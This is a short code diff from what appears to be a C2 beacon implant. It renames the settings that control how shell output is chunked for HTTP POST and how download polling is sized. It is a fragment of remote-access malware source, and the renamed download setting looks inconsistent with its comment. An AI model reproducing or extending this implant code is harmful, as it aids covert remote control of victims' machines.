@@ -98,7 +98,7 @@ void command_shell_send(char * buffer, int length, int type) {
 		 * instead of being dropped at http_put. 64B margin covers the
 		 * per-item crypto/framing overhead so the transport never sees an
 		 * over-cap item. */
-		int cap = setting_int(SETTING_HTTP_POST_MAX);
+		int cap = setting_int(SETTING_C2_CHUNK_POST_POST_SIZE);
 
 		if (post_type == POST_HTTP && cap > 0 && length + 4 + 64 > cap) {
 			command_shell_chunk_sized(buffer, length, type, cap);
@@ -314,7 +314,7 @@ void beacon(LPVOID lpReserved) {
 			} else {
 				/* C-56 (.http-post.client_max_post_get_packet): per-checkin
 				 * download budget in chunked-GET mode; 0 = legacy 4096 */
-				int dl_packet = setting_int(SETTING_HTTP_DL_PACKET);
+				int dl_packet = setting_int(SETTING_C2_CHUNK_POST_PACKET_SIZE);
 				download_poll(command_shell_callback, dl_packet > 0 ? dl_packet : MAX_PACKET_DNS);
 			}
 
